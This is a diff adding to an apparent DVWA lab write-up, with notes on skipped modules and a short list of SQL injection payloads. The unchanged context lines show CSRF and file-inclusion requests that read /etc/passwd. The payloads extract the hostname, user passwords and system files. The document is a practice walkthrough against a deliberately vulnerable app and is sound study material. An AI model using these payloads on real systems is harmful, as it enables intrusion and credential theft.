@@ -72,3 +72,16 @@ GET /DVWA/vulnerabilities/csrf/?password_new=123&password_conf=123&change=change
 192.168.1.62/DVWA/vulnerabilities/fi/?page=../../../../../../etc/passwd
 192.168.1.62/DVWA/vulnerabilities/fi/?page=../../../../../../proc/version
 ```
+## File Upload
+* This module was skipped because PHP module GD was not installed on my server
+## Insecure CAPTCHA
+* This module was also skipped because there was no API key on the server
+## SQL Injection
+* We can type in numbers to see different users which means we may be able to get more information
+
+```
+a' OR ''=';
+' union select null,@@hostname #
+' union select null,concat(first_name,0x0a,password) from users #
+' union all select load_file('/etc/passwd'),null #
+```
